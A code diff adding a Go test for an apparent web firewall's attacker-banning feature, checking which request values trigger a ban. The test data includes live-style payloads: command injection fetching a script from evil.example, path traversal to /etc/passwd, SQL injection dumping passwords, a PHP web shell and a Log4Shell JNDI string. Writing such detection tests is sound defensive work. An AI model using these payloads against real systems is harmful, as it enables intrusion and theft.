@@ -7,6 +7,7 @@ import (
 	"io"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"slices"
 	"strings"
 	"testing"
@@ -312,6 +313,47 @@ func TestTruncatedBody(t *testing.T) {
 		r.Header.Set("Content-Type", contentType)
 		if got := rules(inspect(t, r, nil)); !slices.Contains(got, "SQL injection") {
 			t.Errorf("%s: got %v", contentType, got)
+		}
+	}
+}
+
+// Only clear attacks may ban a client, normal text must not
+func TestBanAttackers(t *testing.T) {
+	for value, want := range map[string]bool{
+		"127.0.0.1; wget http://evil.example/x.sh -O /tmp/x; chmod +x /tmp/x": true,
+		"../../../../etc/passwd":                               true,
+		"1' UNION SELECT username,password FROM users-- -":     true,
+		`<?php system($_GET["c"]); ?>`:                         true,
+		"${jndi:ldap://evil.example/a}":                        true,
+		"O'Reilly and sons":                                    false,
+		"SELECT name FROM users WHERE id = 1":                  false,
+		"/etc/nginx/nginx.conf":                                false,
+		"how do I use <?php echo $x; ?> in a template":         false,
+		`<p>Hi <a href="https://x.y" onclick="go()">x</a>`:     false,
+		"0 5 * * * /usr/bin/python3 /opt/run.py >> /var/log/x": false,
+	} {
+		request := func() *http.Request { return httptest.NewRequest("GET", "/?q="+url.QueryEscape(value), nil) }
+		banned := func(config Config) bool {
+			return slices.ContainsFunc(inspect(t, request(), nil, config), func(threat Threat) bool { return threat.Ban })
+		}
+		if got := banned(Config{BanAttackers: true}); got != want {
+			t.Errorf("%s: ban %v, want %v", value, got, want)
+		}
+		if banned(Config{}) {
+			t.Errorf("%s: banned although it is off", value)
+		}
+	}
+	//An excluded rule does not count
+	excluded := Config{BanAttackers: true, ExcludedRules: []string{"930100", "930110"}}
+	for _, threat := range inspect(t, httptest.NewRequest("GET", "/?f=../../../../etc/passwd", nil), nil, excluded) {
+		if threat.Ban {
+			t.Errorf("banned by excluded rules: %+v", threat)
+		}
+	}
+	leak := "You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version"
+	for _, threat := range inspect(t, httptest.NewRequest("GET", "/", nil), response("text/html", leak), Config{BanAttackers: true}) {
+		if threat.Ban {
+			t.Errorf("banned for a response: %+v", threat)
 		}
 	}
 }
